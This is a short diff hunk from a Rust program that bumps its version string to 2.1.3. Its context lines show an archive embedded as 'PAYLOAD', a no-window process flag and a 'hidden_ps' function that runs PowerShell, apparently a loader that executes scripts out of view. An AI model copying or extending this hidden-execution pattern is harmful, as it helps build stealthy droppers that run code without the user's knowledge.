@@ -11,7 +11,7 @@ use zip::ZipArchive;
 
 const CREATE_NO_WINDOW: u32 = 0x0800_0000;
 const PAYLOAD: &[u8] = include_bytes!("../payload.zip");
-const VERSION: &str = "2.1.2";
+const VERSION: &str = "2.1.3";
 
 fn hidden_ps(script: &str) -> io::Result<std::process::Output> {
     Command::new("powershell")
